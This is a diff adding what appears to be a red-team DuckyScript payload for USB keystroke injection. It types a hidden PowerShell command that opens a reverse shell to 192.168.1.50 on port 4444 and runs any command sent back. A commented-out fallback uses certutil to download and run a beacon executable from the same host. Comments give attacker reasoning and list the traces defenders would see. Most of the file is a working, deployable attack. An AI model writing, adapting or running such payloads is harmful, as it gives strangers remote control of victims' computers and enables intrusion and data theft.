@@ -1,0 +1,48 @@
+REM ============================================================
+REM  05 REVERSE SHELL CALLBACK  -  intermediate
+REM ============================================================
+REM   What it proves: the firewall is open outbound, and a HID
+REM   injection can start an interactive session.
+REM
+REM   ATTACKER VIEW, which is what you asked for:
+REM
+REM   A reverse shell is the real objective. Everything before it is
+REM   only proof of access; this is access you can use. The reason it
+REM   is "reverse" is simple - the target connects OUT to you, and
+REM   firewalls almost always allow outbound.
+REM
+REM   The catch, and the reason this is intermediate and not expert:
+REM   the payload (nc.exe or similar) must already be on the target
+REM   or reachable from the internet. A HID keyboard cannot upload a
+REM   file - it can only type. So this script downloads one. That
+REM   download is loud: EDR sees it, and so does any proxy log.
+REM
+REM   *** CHANGE THE IP AND PORT BEFORE RUNNING. ***
+REM   Listen first on your own machine:
+REM       nc -lvnp 4444
+REM ============================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING powershell -w hidden -c "$c=New-Object System.Net.Sockets.TCPClient('192.168.1.50',4444);$s=$c.GetStream();$r=New-Object System.IO.StreamReader($s);$w=New-Object System.IO.StreamWriter($s);$w.AutoFlush=$true;while($c.Connected){$w.WriteLine((iex ($r.ReadLine() 2>&1 | Out-String)))}"
+DELAY 1200
+ENTER
+
+REM ------------------------------------------------------------
+REM   If PowerShell is restricted, the alternative is certutil to
+REM   pull a binary and run it. Both are loud. Both are logged.
+REM   ------------------------------------------------------------
+REM STRINGLN certutil -urlcache -split -f http://192.168.1.50/beacon.exe %TEMP%\b.exe
+REM DELAY 3000
+REM STRINGLN %TEMP%\b.exe
+REM DELAY 800
+
+REM ------------------------------------------------------------
+REM   WHAT THE TARGET SEES IF ANYONE LOOKS
+REM   - a powershell.exe process with no window
+REM   - an outbound connection on port 4444
+REM   - no user activity at the keyboard
+REM   Three signals. This is why red teams are loud on purpose:
+REM   the value is in proving the detection would have fired.
+REM ------------------------------------------------------------
